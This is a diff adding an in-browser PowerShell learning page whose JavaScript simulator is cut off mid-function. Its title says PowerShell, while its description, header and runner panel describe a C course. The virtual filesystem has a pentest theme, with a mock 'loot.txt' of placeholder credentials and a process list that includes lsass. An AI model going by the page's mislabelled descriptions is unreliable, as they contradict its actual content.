@@ -1,0 +1,897 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PowerShell Lab — Learn PowerShell by Running It</title>
+<meta name="description" content="An interactive C course with a real in-browser C interpreter: syntax, control flow, functions, pointers, then the security side. Part of the G.M.I programming-languages series.">
+<style>
+:root{
+  --bg:#eef1f5; --panel:#f8fafc; --ink:#1e293b; --muted:#64748b; --line:#dbe2ea;
+  --accent:#2b5c8a; --accent2:#5a8bb0; --good:#15a34a; --bad:#e11d48; --warn:#d97706;
+  --code-bg:#0f172a; --code-ink:#cbd5e1; --code-key:#e2e8f0; --code-str:#a7f3d0; --code-num:#fdba74; --code-com:#64748b;
+  --radius:14px; --shadow:0 6px 24px rgba(30,41,59,.13);
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --bg:#0b1220; --panel:#131c2e; --ink:#e2e8f0; --muted:#94a3b8; --line:#273449;
+    --accent:#94a3b8; --accent2:#64748b; --code-bg:#070d18; --shadow:0 6px 24px rgba(0,0,0,.5);
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#0b1220; --panel:#131c2e; --ink:#e2e8f0; --muted:#94a3b8; --line:#273449;
+  --accent:#94a3b8; --accent2:#64748b; --code-bg:#070d18; --shadow:0 6px 24px rgba(0,0,0,.5);
+}
+*{box-sizing:border-box}
+html,body{margin:0;height:100%}
+body{background:var(--bg);color:var(--ink);font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;flex-direction:column}
+code,pre,.mono{font-family:"SF Mono",ui-monospace,"JetBrains Mono",Menlo,Consolas,monospace}
+a{color:var(--accent);text-decoration:none}
+.hidden{display:none !important}
+header{display:flex;align-items:center;gap:14px;padding:12px 18px;background:var(--panel);border-bottom:1px solid var(--line);position:sticky;top:0;z-index:30}
+.logo{display:flex;align-items:center;gap:10px;font-weight:800;letter-spacing:.3px}
+.logo .mark{width:30px;height:30px;border-radius:8px;background:linear-gradient(135deg,#64748b,#334155);display:grid;place-items:center;color:#fff;font-weight:800;font-size:15px}
+.logo small{display:block;font-weight:500;color:var(--muted);font-size:11px;letter-spacing:.5px}
+header .spacer{flex:1}
+.progresswrap{display:flex;align-items:center;gap:10px;min-width:180px}
+.progressbar{flex:1;height:8px;background:var(--line);border-radius:6px;overflow:hidden}
+.progressbar>span{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--accent),var(--accent2));transition:width .4s ease}
+.btn{border:1px solid var(--line);background:var(--panel);color:var(--ink);padding:8px 12px;border-radius:9px;cursor:pointer;font-size:13px;font-weight:600}
+.btn:hover{border-color:var(--accent)}
+.btn.primary{background:var(--accent);color:#fff;border-color:var(--accent)}
+.btn.primary:hover{filter:brightness(1.08)}
+.btn.sm{padding:5px 9px;font-size:12px}
+.btn:disabled{opacity:.75;cursor:default}
+.btn.qopt:hover:not(:disabled){border-color:var(--accent);background:var(--bg)}
+.shell{flex:1;display:flex;min-height:0}
+nav.side{width:290px;flex-shrink:0;background:var(--panel);border-right:1px solid var(--line);overflow:auto;padding:14px 10px}
+.side .part{font-size:11px;text-transform:uppercase;letter-spacing:1.2px;color:var(--muted);margin:16px 10px 6px;font-weight:800}
+.side .mod{font-size:12px;color:var(--muted);margin:10px 10px 2px;font-weight:700}
+.side a.lesson{display:flex;align-items:center;gap:8px;padding:7px 10px;border-radius:8px;color:var(--ink);cursor:pointer;font-size:13.5px}
+.side a.lesson:hover{background:var(--bg)}
+.side a.lesson.active{background:color-mix(in srgb,var(--accent) 16%,transparent);color:var(--accent);font-weight:700}
+.side a.lesson .tick{width:16px;height:16px;border-radius:50%;border:2px solid var(--line);flex-shrink:0;display:grid;place-items:center;font-size:10px}
+.side a.lesson.done .tick{background:var(--good);border-color:var(--good);color:#fff}
+main{flex:1;min-width:0;display:flex;flex-direction:column}
+.content{flex:1;overflow:auto;padding:30px 40px 60px;max-width:860px;width:100%;margin:0 auto}
+.lesson-head .crumb{color:var(--muted);font-size:12px;text-transform:uppercase;letter-spacing:1px;font-weight:700}
+.lesson-head h1{font-size:28px;margin:6px 0 4px}
+.lesson-body h2{font-size:19px;margin:26px 0 8px}
+.lesson-body h3{font-size:15px;margin:18px 0 6px;color:var(--muted);text-transform:uppercase;letter-spacing:.5px}
+.lesson-body p{margin:10px 0}
+.lesson-body ul,.lesson-body ol{margin:10px 0 10px 22px}
+.lesson-body li{margin:4px 0}
+.lesson-body code{background:color-mix(in srgb,var(--accent) 14%,transparent);color:var(--accent);padding:1px 6px;border-radius:6px;font-size:13px}
+.note{border-left:3px solid var(--accent2);background:color-mix(in srgb,var(--accent2) 14%,transparent);padding:10px 14px;border-radius:8px;margin:14px 0}
+.note.warn{border-color:var(--warn);background:color-mix(in srgb,var(--warn) 10%,transparent)}
+.note.bad{border-color:var(--bad);background:color-mix(in srgb,var(--bad) 9%,transparent)}
+.note b{color:var(--ink)}
+.kbd{display:inline-block;border:1px solid var(--line);border-bottom-width:2px;border-radius:6px;padding:0 6px;font-size:12px;background:var(--panel)}
+table.tbl{border-collapse:collapse;width:100%;margin:12px 0;font-size:13px}
+table.tbl th,table.tbl td{border:1px solid var(--line);padding:6px 10px;text-align:left}
+table.tbl th{background:var(--bg);font-weight:700}
+.codeblock{background:var(--code-bg);border-radius:12px;margin:14px 0;overflow:hidden;box-shadow:var(--shadow)}
+.codeblock .cbhead{display:flex;align-items:center;gap:8px;padding:8px 12px;border-bottom:1px solid rgba(255,255,255,.06)}
+.codeblock .cbhead .t{color:#94a3b8;font-size:11px;letter-spacing:1px;text-transform:uppercase;font-weight:700}
+.codeblock pre{margin:0;padding:14px 16px;color:var(--code-ink);font-size:13px;line-height:1.7;overflow:auto;white-space:pre}
+.tok-key{color:var(--code-key);font-weight:600}.tok-str{color:var(--code-str)}.tok-num{color:var(--code-num)}.tok-com{color:var(--code-com);font-style:italic}.tok-pre{color:#c4b5fd}
+.exercise{border:1px solid var(--line);border-radius:14px;padding:16px 18px;margin:22px 0;background:var(--panel)}
+.exercise h3{margin:0 0 6px;color:var(--accent);text-transform:none;letter-spacing:0;font-size:15px}
+.exercise textarea{width:100%;min-height:100px;background:var(--code-bg);color:var(--code-ink);border:1px solid var(--line);border-radius:10px;padding:12px;font-family:"SF Mono",ui-monospace,monospace;font-size:13px;resize:vertical}
+.exercise .row{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap;align-items:center}
+.verdict{font-weight:700;font-size:13px}
+.verdict.ok{color:var(--good)}.verdict.no{color:var(--bad)}
+.exout{margin-top:10px;background:var(--code-bg);color:var(--code-ink);border-radius:8px;padding:10px 12px;font-family:"SF Mono",monospace;font-size:12.5px;white-space:pre-wrap;min-height:10px}
+.lesson-nav{display:flex;justify-content:space-between;margin-top:40px;gap:10px}
+.termtoggle{position:fixed;right:0;top:50%;transform:translateY(-50%);z-index:44;background:linear-gradient(180deg,var(--accent),var(--accent2));color:#fff;border:0;border-radius:12px 0 0 12px;padding:16px 9px;cursor:pointer;font-weight:800;font-size:12px;writing-mode:vertical-rl;letter-spacing:2px;text-transform:uppercase;box-shadow:-5px 0 18px rgba(30,41,59,.22)}
+.termtoggle:hover{filter:brightness(1.08);padding-right:12px}
+.termbackdrop{position:fixed;inset:0;background:rgba(15,23,42,.4);z-index:45;opacity:0;visibility:hidden;transition:opacity .2s}
+.termbackdrop.show{opacity:1;visibility:visible}
+.termpanel{position:fixed;top:0;right:0;bottom:0;width:480px;max-width:94vw;background:var(--panel);border-left:1px solid var(--line);box-shadow:-12px 0 34px rgba(15,23,42,.25);display:flex;flex-direction:column;transform:translateX(102%);transition:transform .3s cubic-bezier(.4,0,.2,1);z-index:46}
+.termpanel.open{transform:none}
+.termpanel .thead{display:flex;align-items:center;gap:8px;padding:13px 16px;border-bottom:1px solid var(--line);background:linear-gradient(90deg,color-mix(in srgb,var(--accent) 12%,transparent),transparent)}
+.termpanel .thead .title{font-weight:800;font-size:14px;letter-spacing:.3px}
+.termpanel .thead .title b{color:var(--accent2)}
+.termpanel .editor{display:flex;flex-direction:column;border-bottom:1px solid var(--line)}
+.termpanel .editor textarea{height:200px;border:0;background:var(--code-bg);color:var(--code-ink);padding:12px 14px;font-family:"SF Mono",ui-monospace,monospace;font-size:13px;resize:vertical;outline:none}
+.termpanel .editbar{display:flex;gap:8px;padding:9px 12px;align-items:center;flex-wrap:wrap}
+.termpanel .result{flex:1;overflow:auto;padding:12px 14px}
+main{transition:margin-right .3s cubic-bezier(.4,0,.2,1)}
+@media (min-width:1101px){ body.term-open main{margin-right:480px} }
+.result .err{color:var(--bad);font-family:"SF Mono",monospace;font-size:12.5px;white-space:pre-wrap;background:color-mix(in srgb,var(--bad) 8%,transparent);padding:8px 10px;border-radius:8px}
+.result .ok{color:var(--muted);font-size:12px;margin-bottom:6px}
+.result pre.cout{margin:0;color:var(--code-ink);background:var(--code-bg);padding:10px 12px;border-radius:8px;font-size:12.5px;white-space:pre-wrap;line-height:1.6}
+.quickref{display:flex;flex-wrap:wrap;gap:6px;padding:8px 14px;border-bottom:1px solid var(--line);background:var(--bg)}
+.quickref .chip{font-size:11px;border:1px solid var(--line);border-radius:20px;padding:3px 10px;background:var(--panel);cursor:pointer}
+.quickref .chip:hover{border-color:var(--accent)}
+.quickref .chip b{color:var(--accent)}
+@media (max-width:900px){
+  nav.side{position:fixed;left:0;top:55px;bottom:0;z-index:40;transform:translateX(-100%);transition:transform .25s}
+  nav.side.open{transform:none}
+  .content{padding:20px 16px 50px}
+}
+.menu-btn{display:none}
+@media (max-width:900px){.menu-btn{display:inline-block}}
+</style>
+</head>
+<body>
+<header>
+  <button class="btn sm menu-btn" onclick="document.querySelector('nav.side').classList.toggle('open')">☰</button>
+  <div class="logo"><span class="mark">C</span><div>C&nbsp;Lab<small>learn by running real code · G.M.I</small></div></div>
+  <a class="btn sm" href="index.html" title="Back to all languages" style="text-decoration:none">← All labs</a>
+  <div class="spacer"></div>
+  <div class="progresswrap"><div class="progressbar"><span id="progfill"></span></div><small id="progtxt" style="color:var(--muted)">0%</small></div>
+  <button class="btn sm" id="themebtn" title="Toggle theme">◐</button>
+</header>
+<div class="shell">
+  <nav class="side" id="side"></nav>
+  <main>
+    <div class="content" id="content"></div>
+    <button class="termtoggle" id="termtoggle" onclick="openTerm()">▦ PowerShell Runner</button>
+    <div class="termbackdrop" id="termbackdrop" onclick="closeTerm()"></div>
+    <aside class="termpanel" id="termpanel" aria-label="C runner">
+      <div class="thead">
+        <span class="title">C <b>Runner</b></span>
+        <div class="spacer" style="flex:1"></div>
+        <button class="btn sm" onclick="document.getElementById('cinput').value='';document.getElementById('result').innerHTML='';" title="Clear">↺ Clear</button>
+        <button class="btn sm" onclick="closeTerm()" title="Close">✕</button>
+      </div>
+      <div class="quickref" id="quickref"></div>
+      <div class="editor">
+        <textarea id="cinput" spellcheck="false" placeholder="printf(&quot;Hello, world&#92;n&quot;);"></textarea>
+        <div class="editbar">
+          <button class="btn primary sm" onclick="runConsole()">► Run</button>
+          <small style="color:var(--muted)">Real C interpreter — <span class="kbd">Ctrl/⌘+Enter</span></small>
+        </div>
+      </div>
+      <div class="result" id="result"><div class="ok">Output appears here. Press <b>► Run</b> on any example, or write C and Run. (<code>#include</code> and <code>main()</code> optional.)</div></div>
+    </aside>
+  </main>
+</div>
+<script>
+/* ============ Mini-C interpreter (testable, no DOM) ============ */
+/* PowerShell simulator — tokenizer + parser + evaluator.
+   Scope: variables, pipelines, comparison/logical operators, arrays @(),
+   hashtables @{}, if/elseif/else, foreach, while, for, functions, and a set
+   of simulated cmdlets over a small in-memory dataset + virtual filesystem. */
+(function(global){
+"use strict";
+
+/* ---------- virtual environment ---------- */
+function newFS(){
+  return {
+    cwd:"C:\\Users\\gmi",
+    files:{
+      "C:\\Users\\gmi\\notes.txt":"recon\nexploit\nreport\n",
+      "C:\\Users\\gmi\\hosts.txt":"web01\nweb02\ndb01\n",
+      "C:\\Users\\gmi\\loot.txt":"user:admin\npass:P@ssw0rd\ntoken:abc123\n"
+    },
+    dir:["notes.txt","hosts.txt","loot.txt","scripts"]
+  };
+}
+var PROCS=[
+  {Name:"System",Id:4,CPU:0},
+  {Name:"explorer",Id:1204,CPU:12},
+  {Name:"powershell",Id:5012,CPU:3},
+  {Name:"chrome",Id:7820,CPU:88},
+  {Name:"lsass",Id:712,CPU:1},
+  {Name:"notepad",Id:9140,CPU:0}
+];
+var SERVICES=[
+  {Name:"WinRM",Status:"Running"},
+  {Name:"Spooler",Status:"Stopped"},
+  {Name:"Dnscache",Status:"Running"},
+  {Name:"W32Time",Status:"Running"}
+];
+
+/* ---------- tokenizer ---------- */
+function tokenize(src){
+  var toks=[],i=0,n=src.length;
+  var ops=["-eq","-ne","-gt","-ge","-lt","-le","-match","-notmatch","-like","-notlike","-and","-or","-not","-contains","-in","-replace","-join","-split",
+           "+=","-=","*=","/=","++","--","::","|","(",")","{","}","[","]",",",";","=","+","-","*","/","%",".","@(","@{"];
+  function isIdCh(c){return /[A-Za-z0-9_\-]/.test(c);}
+  while(i<n){
+    var c=src[i];
+    if(c===" "||c==="\t"||c==="\r"){i++;continue;}
+    if(c==="\n"){toks.push({t:"nl"});i++;continue;}
+    if(c==="#"){while(i<n&&src[i]!=="\n")i++;continue;}
+    // strings
+    if(c==='"'||c==="'"){
+      var q=c,j=i+1,s="";
+      while(j<n&&src[j]!==q){ if(src[j]==="`"&&q==='"'){s+=src[j+1];j+=2;continue;} s+=src[j++]; }
+      j++; toks.push({t:"str",v:s,dq:q==='"'}); i=j; continue;
+    }
+    // variables
+    if(c==="$"){
+      var j2=i+1,name="";
+      if(src[j2]==="{"){ j2++; while(j2<n&&src[j2]!=="}")name+=src[j2++]; j2++; }
+      else { while(j2<n&&/[A-Za-z0-9_:]/.test(src[j2]))name+=src[j2++]; }
+      toks.push({t:"var",v:name}); i=j2; continue;
+    }
+    // numbers
+    if(/[0-9]/.test(c)||(c==="."&&/[0-9]/.test(src[i+1]||""))){
+      var j3=i,num="";
+      if(src[j3]==="0"&&(src[j3+1]==="x"||src[j3+1]==="X")){num="0x";j3+=2;while(j3<n&&/[0-9a-fA-F]/.test(src[j3]))num+=src[j3++];toks.push({t:"num",v:parseInt(num,16)});i=j3;continue;}
+      while(j3<n&&/[0-9.]/.test(src[j3]))num+=src[j3++];
+      toks.push({t:"num",v:parseFloat(num)}); i=j3; continue;
+    }
+    // @( and @{
+    if(c==="@"&&(src[i+1]==="("||src[i+1]==="{")){ toks.push({t:"op",v:"@"+src[i+1]}); i+=2; continue; }
+    // multi-char operators (dash-words first)
+    var matched=null;
+    for(var o=0;o<ops.length;o++){ if(src.substr(i,ops[o].length)===ops[o]){ matched=ops[o]; break; } }
+    // ensure -eq style ops are whole words
+    if(matched&&matched.length>1&&matched[0]==="-"&&/[A-Za-z]/.test(matched[1])){
+      var after=src[i+matched.length];
+      if(after&&/[A-Za-z0-9]/.test(after)) matched=null;
+    }
+    if(matched){ toks.push({t:"op",v:matched}); i+=matched.length; continue; }
+    // identifiers / cmdlets / bare words
+    if(isIdCh(c)){
+      var j4=i,id="";
+      while(j4<n&&isIdCh(src[j4]))id+=src[j4++];
+      toks.push({t:"id",v:id}); i=j4; continue;
+    }
+    i++; // skip unknown
+  }
+  toks.push({t:"eof"});
+  return toks;
+}
+
+/* ---------- parser (pipelines of commands / expressions / statements) ---------- */
+function Parser(toks){this.toks=toks;this.p=0;}
+Parser.prototype.peek=function(k){return this.toks[this.p+(k||0)];};
+Parser.prototype.next=function(){return this.toks[this.p++];};
+Parser.prototype.is=function(t,v){var k=this.peek();return k.t===t&&(v===undefined||k.v===v);};
+Parser.prototype.eat=function(t,v){if(!this.is(t,v))throw new Error("expected "+(v||t)+" but got "+JSON.stringify(this.peek()));return this.next();};
+Parser.prototype.skipNl=function(){while(this.is("nl")||this.is("op",";"))this.next();};
+
+Parser.prototype.parseProgram=function(){
+  var stmts=[]; this.skipNl();
+  while(!this.is("eof")){ stmts.push(this.parseStatement()); this.skipNl(); }
+  return {k:"block",body:stmts};
+};
+Parser.prototype.parseBlock=function(){
+  this.eat("op","{"); var stmts=[]; this.skipNl();
+  while(!this.is("op","}")&&!this.is("eof")){ stmts.push(this.parseStatement()); this.skipNl(); }
+  this.eat("op","}"); return {k:"block",body:stmts};
+};
+Parser.prototype.parseStatement=function(){
+  if(this.is("id","if")) return this.parseIf();
+  if(this.is("id","foreach")) return this.parseForeach();
+  if(this.is("id","while")) return this.parseWhile();
+  if(this.is("id","for")) return this.parseFor();
+  if(this.is("id","function")) return this.parseFunction();
+  // assignment: $x = expr  (also += etc.)
+  if(this.is("var")&&this.peek(1).t==="op"&&/^[+\-*/]?=$/.test(this.peek(1).v)){
+    var name=this.next().v; var op=this.next().v; var val=this.parsePipeline();
+    return {k:"assign",name:name,op:op,val:val};
+  }
+  return {k:"exprstmt",e:this.parsePipeline()};
+};
+Parser.prototype.parseIf=function(){
+  this.eat("id","if"); this.eat("op","("); var cond=this.parsePipeline(); this.eat("op",")");
+  var then=this.parseBlock(); var elifs=[],els=null;
+  this.skipNlInline();
+  while(this.is("id","elseif")){ this.next(); this.eat("op","("); var c=this.parsePipeline(); this.eat("op",")"); elifs.push({cond:c,body:this.parseBlock()}); this.skipNlInline(); }
+  if(this.is("id","else")){ this.next(); els=this.parseBlock(); }
+  return {k:"if",cond:cond,then:then,elifs:elifs,els:els};
+};
+Parser.prototype.skipNlInline=function(){ // allow newline before elseif/else
+  var save=this.p; while(this.is("nl"))this.next();
+  if(this.is("id","elseif")||this.is("id","else"))return; this.p=save;
+};
+Parser.prototype.parseForeach=function(){
+  this.eat("id","foreach"); this.eat("op","("); var v=this.eat("var").v; this.eat("id","in"); var coll=this.parsePipeline(); this.eat("op",")");
+  return {k:"foreach",v:v,coll:coll,body:this.parseBlock()};
+};
+Parser.prototype.parseWhile=function(){
+  this.eat("id","while"); this.eat("op","("); var cond=this.parsePipeline(); this.eat("op",")");
+  return {k:"while",cond:cond,body:this.parseBlock()};
+};
+Parser.prototype.parseFor=function(){
+  this.eat("id","for"); this.eat("op","(");
+  var init=this.parseStatement(); this.eat("op",";");
+  var cond=this.parsePipeline(); this.eat("op",";");
+  var step=this.parseStatement(); this.eat("op",")");
+  return {k:"for",init:init,cond:cond,step:step,body:this.parseBlock()};
+};
+Parser.prototype.parseFunction=function(){
+  this.eat("id","function"); var name=this.eat("id").v;
+  var params=[];
+  if(this.is("op","(")){ this.next(); while(!this.is("op",")")&&!this.is("eof")){ if(this.is("var"))params.push(this.next().v); else this.next(); if(this.is("op",","))this.next(); } this.eat("op",")"); }
+  var body=this.parseBlock(); return {k:"func",name:name,params:params,body:body};
+};
+
+Parser.prototype.parsePipeline=function(){
+  var stages=[this.parseExpr()];
+  while(this.is("op","|")){ this.next(); stages.push(this.parseCommand()); }
+  if(stages.length===1) return stages[0];
+  return {k:"pipe",stages:stages};
+};
+// a command in a pipeline: cmdlet name + args, possibly with a {scriptblock}
+Parser.prototype.parseCommand=function(){
+  if(this.is("id")){
+    var name=this.next().v; var args=[];
+    while(!this.is("op","|")&&!this.is("op",")")&&!this.is("op","}")&&!this.is("op","]")&&!this.is("op",",")&&!this.is("nl")&&!this.is("op",";")&&!this.is("eof")){
+      if(this.is("op","{")){ args.push({k:"scriptblock",body:this.parseBlock()}); }
+      else if(this.is("op","-")&&this.peek(1).t==="id"){ this.next(); args.push({k:"param",name:this.eat("id").v}); }
+      else if(this.is("id")){ args.push({k:"str",v:this.parseBareword(),dq:false}); }
+      else args.push(this.parseExpr());
+    }
+    return {k:"cmd",name:name,args:args};
+  }
+  return this.parseExpr();
+};
+Parser.prototype.parseBareword=function(){
+  var s=this.next().v;
+  while((this.is("op",".")||this.is("op","-"))&&this.peek(1).t==="id"){ var sep=this.next().v; s+=sep+this.next().v; }
+  return s;
+};
+
+/* expression precedence: logical -> comparison -> add -> mul -> unary -> postfix -> primary */
+Parser.prototype.parseExpr=function(){ return this.parseLogic(); };
+Parser.prototype.parseLogic=function(){
+  var l=this.parseCompare();
+  while(this.is("op","-and")||this.is("op","-or")){ var op=this.next().v; var r=this.parseCompare(); l={k:"bin",op:op,l:l,r:r}; }
+  return l;
+};
+var CMP={"-eq":1,"-ne":1,"-gt":1,"-ge":1,"-lt":1,"-le":1,"-match":1,"-notmatch":1,"-like":1,"-notlike":1,"-contains":1,"-replace":1,"-join":1,"-split":1};
+Parser.prototype.parseCompare=function(){
+  var l=this.parseAdd();
+  while(this.peek().t==="op"&&CMP[this.peek().v]){ var op=this.next().v; var r=this.parseAdd(); l={k:"bin",op:op,l:l,r:r}; }
+  return l;
+};
+Parser.prototype.parseAdd=function(){
+  var l=this.parseMul();
+  while(this.is("op","+")||this.is("op","-")){ var op=this.next().v; var r=this.parseMul(); l={k:"bin",op:op,l:l,r:r}; }
+  return l;
+};
+Parser.prototype.parseMul=function(){
+  var l=this.parseUnary();
+  while(this.is("op","*")||this.is("op","/")||this.is("op","%")){ var op=this.next().v; var r=this.parseUnary(); l={k:"bin",op:op,l:l,r:r}; }
+  return l;
+};
+Parser.prototype.parseUnary=function(){
+  if(this.is("op","-not")||this.is("op","-")){ var op=this.next().v; return {k:"un",op:op,e:this.parseUnary()}; }
+  return this.parsePostfix();
+};
+Parser.prototype.parsePostfix=function(){
+  var e=this.parsePrimary();
+  for(;;){
+    if(this.is("op","[")){ this.next(); var idx=this.parseExpr(); this.eat("op","]"); e={k:"index",o:e,i:idx}; }
+    else if(this.is("op",".")){ this.next();
+      var prop=this.next().v;
+      if(this.is("op","(")){ this.next(); var a=[]; while(!this.is("op",")")){ a.push(this.parseExpr()); if(this.is("op",","))this.next(); } this.eat("op",")"); e={k:"method",o:e,m:prop,args:a}; }
+      else e={k:"prop",o:e,p:prop};
+    }
+    else break;
+  }
+  return e;
+};
+Parser.prototype.parsePrimary=function(){
+  var k=this.peek();
+  if(k.t==="num"){ this.next(); return {k:"num",v:k.v}; }
+  if(k.t==="str"){ this.next(); return {k:"str",v:k.v,dq:k.dq}; }
+  if(k.t==="var"){ this.next(); return {k:"var",v:k.v}; }
+  if(k.t==="op"&&k.v==="@("){ this.next(); var items=[]; this.skipNl(); while(!this.is("op",")")){ items.push(this.parseExpr()); if(this.is("op",",")||this.is("nl")||this.is("op",";"))this.next(); this.skipNl(); } this.eat("op",")"); return {k:"array",items:items}; }
+  if(k.t==="op"&&k.v==="@{"){ this.next(); var pairs=[]; this.skipNl(); while(!this.is("op","}")){ var key=this.next().v; this.eat("op","="); var val=this.parseExpr(); pairs.push({key:key,val:val}); if(this.is("op",";")||this.is("nl")||this.is("op",","))this.next(); this.skipNl(); } this.eat("op","}"); return {k:"hash",pairs:pairs}; }
+  if(k.t==="op"&&k.v==="("){ this.next(); var e=this.parsePipeline(); this.eat("op",")"); return e; }
+  if(k.t==="op"&&k.v==="{"){ return {k:"scriptblock",body:this.parseBlock()}; }
+  // bare word / cmdlet invocation as an expression
+  if(k.t==="id"){ return this.parseCommand(); }
+  this.next(); return {k:"str",v:""};
+}
+
+/* ---------- evaluator ---------- */
+function PSH(){ this.fs=newFS(); this.funcs={}; }
+PSH.prototype.run=function(src){
+  this.out=[]; this.vars={}; this.suppress=0;
+  try{
+    var toks=tokenize(src);
+    var prog=new Parser(toks).parseProgram();
+    var r=this.execBlock(prog,this.vars);
+    // trailing expression values auto-print (PowerShell behavior)
+    return {out:this.out.join("\n")+(this.out.length?"\n":""),code:0};
+  }catch(e){ return {out:this.out.join("\n")+(this.out.length?"\n":"")+"ERROR: "+e.message,code:1,error:e.message}; }
+};
+PSH.prototype.emit=function(v){ if(v===undefined||v===null)return; if(Array.isArray(v)){v.forEach(x=>this.emit(x));return;} this.out.push(this.fmt(v)); };
+PSH.prototype.fmt=function(v){
+  if(v===null||v===undefined)return "";
+  if(typeof v==="boolean")return v?"True":"False";
+  if(typeof v==="object"){ if(Array.isArray(v))return v.map(x=>this.fmt(x)).join(" ");
+    // object: key=value table-ish
+    return Object.keys(v).map(k=>k+"="+this.fmt(v[k])).join("; "); }
+  return String(v);
+};
+PSH.prototype.execBlock=function(node,env){ var last=null; for(var i=0;i<node.body.length;i++){ last=this.exec(node.body[i],env); } return last; };
+PSH.prototype.exec=function(s,env){
+  switch(s.k){
+    case "block": return this.execBlock(s,env);
+    case "assign":{ var v=this.evalNode(s.val,env); if(s.op!=="="){ var cur=this.num(env[s.name]); v=s.op==="+="?cur+this.num(v):s.op==="-="?cur-this.num(v):s.op==="*="?cur*this.num(v):cur/this.num(v); } env[s.name]=v; return null; }
+    case "exprstmt":{ var val=this.evalNode(s.e,env); if(this.suppress===0&&val!==undefined&&val!==null&&s.e.k!=="assign") this.emit(val); return val; }
+    case "if":{ if(this.truthy(this.evalNode(s.cond,env)))return this.execBlock(s.then,env);
+      for(var i=0;i<s.elifs.length;i++){ if(this.truthy(this.evalNode(s.elifs[i].cond,env)))return this.execBlock(s.elifs[i].body,env); }
+      if(s.els)return this.execBlock(s.els,env); return null; }
+    case "foreach":{ var coll=this.toArray(this.evalNode(s.coll,env)); for(var j=0;j<coll.length;j++){ env[s.v]=coll[j]; this.execBlock(s.body,env); } return null; }
+    case "while":{ var guard=0; while(this.truthy(this.evalNode(s.cond,env))){ this.execBlock(s.body,env); if(++guard>100000)break; } return null; }
+    case "for":{ this.exec(s.init,env); var g=0; while(this.truthy(this.evalNode(s.cond,env))){ this.execBlock(s.body,env); this.exec(s.step,env); if(++g>100000)break; } return null; }
+    case "func":{ this.funcs[s.name.toLowerCase()]=s; return null; }
+    default: return this.evalNode(s,env);
+  }
+};
+PSH.prototype.evalNode=function(n,env){
+  switch(n.k){
+    case "num": return n.v;
+    case "str": return n.dq?this.interp(n.v,env):n.v;
+    case "var": return env[n.v]!==undefined?env[n.v]:(this.vars[n.v]!==undefined?this.vars[n.v]:null);
+    case "array": return n.items.map(it=>this.evalNode(it,env));
+    case "hash":{ var o={}; n.pairs.forEach(p=>{o[p.key]=this.evalNode(p.val,env);}); return o; }
+    case "scriptblock": return {__sb:n.body};
+    case "bin": return this.binop(n.op,n.l,n.r,env);
+    case "un":{ var v=this.evalNode(n.e,env); return n.op==="-not"?!this.truthy(v):-this.num(v); }
+    case "index":{ var o=this.evalNode(n.o,env); var i=this.evalNode(n.i,env); if(Array.isArray(o))return o[(i%o.length+o.length)%o.length]; if(o&&typeof o==="object")return o[i]; return null; }
+    case "prop":{ var ob=this.evalNode(n.o,env); return this.getProp(ob,n.p); }
+    case "method":{ var mob=this.evalNode(n.o,env); var ar=n.args.map(a=>this.evalNode(a,env)); return this.callMethod(mob,n.m,ar); }
+    case "pipe": return this.evalPipe(n,env);
+    case "cmd": return this.evalCmd(n,env,null);
+    default: return null;
+  }
+};
+PSH.prototype.interp=function(str,env){ // "$var text" interpolation
+  var self=this;
+  return str.replace(/\$\{([^}]+)\}/g,function(_,m){return self.fmt(env[m]!==undefined?env[m]:self.vars[m]||"");})
+            .replace(/\$([A-Za-z_][A-Za-z0-9_]*)/g,function(_,m){return self.fmt(env[m]!==undefined?env[m]:(self.vars[m]!==undefined?self.vars[m]:""));});
+};
+PSH.prototype.binop=function(op,ln,rn,env){
+  var a=this.evalNode(ln,env), b=this.evalNode(rn,env);
+  switch(op){
+    case "+": if(Array.isArray(a))return a.concat(b); if(typeof a==="string"||typeof b==="string")return this.fmt(a)+this.fmt(b); return this.num(a)+this.num(b);
+    case "-": return this.num(a)-this.num(b);
+    case "*": if(typeof a==="string")return a.repeat(this.num(b)); return this.num(a)*this.num(b);
+    case "/": return this.num(a)/this.num(b);
+    case "%": return this.num(a)%this.num(b);
+    case "-eq": return this.eq(a,b); case "-ne": return !this.eq(a,b);
+    case "-gt": return this.num(a)>this.num(b); case "-ge": return this.num(a)>=this.num(b);
+    case "-lt": return this.num(a)<this.num(b); case "-le": return this.num(a)<=this.num(b);
+    case "-and": return this.truthy(a)&&this.truthy(b); case "-or": return this.truthy(a)||this.truthy(b);
+    case "-match": return new RegExp(this.fmt(b)).test(this.fmt(a));
+    case "-notmatch": return !new RegExp(this.fmt(b)).test(this.fmt(a));
+    case "-like": return this.like(this.fmt(a),this.fmt(b)); case "-notlike": return !this.like(this.fmt(a),this.fmt(b));
+    case "-contains": return this.toArray(a).some(x=>this.eq(x,b));
+    case "-replace": return this.fmt(a).replace(new RegExp(this.fmt(b),"g"),"");
+    case "-join": return this.toArray(a).map(x=>this.fmt(x)).join(this.fmt(b));
+    case "-split": return this.fmt(a).split(new RegExp(this.fmt(b)));
+  }
+  return null;
+};
+PSH.prototype.like=function(s,pat){ var re="^"+pat.replace(/[.+^${}()|[\]\\]/g,"\\$&").replace(/\*/g,".*").replace(/\?/g,".")+"$"; return new RegExp(re,"i").test(s); };
+PSH.prototype.eq=function(a,b){ if(typeof a==="number"||typeof b==="number")return this.num(a)===this.num(b); return this.fmt(a).toLowerCase()===this.fmt(b).toLowerCase(); };
+PSH.prototype.num=function(v){ if(typeof v==="number")return v; if(typeof v==="boolean")return v?1:0; var f=parseFloat(v); return isNaN(f)?0:f; };
+PSH.prototype.truthy=function(v){ if(Array.isArray(v))return v.length>0; if(typeof v==="number")return v!==0; if(typeof v==="string")return v.length>0&&v!=="0"; return !!v; };
+PSH.prototype.toArray=function(v){ if(Array.isArray(v))return v; if(v===null||v===undefined)return []; return [v]; };
+PSH.prototype.getProp=function(o,p){
+  var pl=p.toLowerCase();
+  if(Array.isArray(o)){ if(pl==="count"||pl==="length")return o.length; return o.map(x=>this.getProp(x,p)); }
+  if(typeof o==="string"){ if(pl==="length")return o.length; }
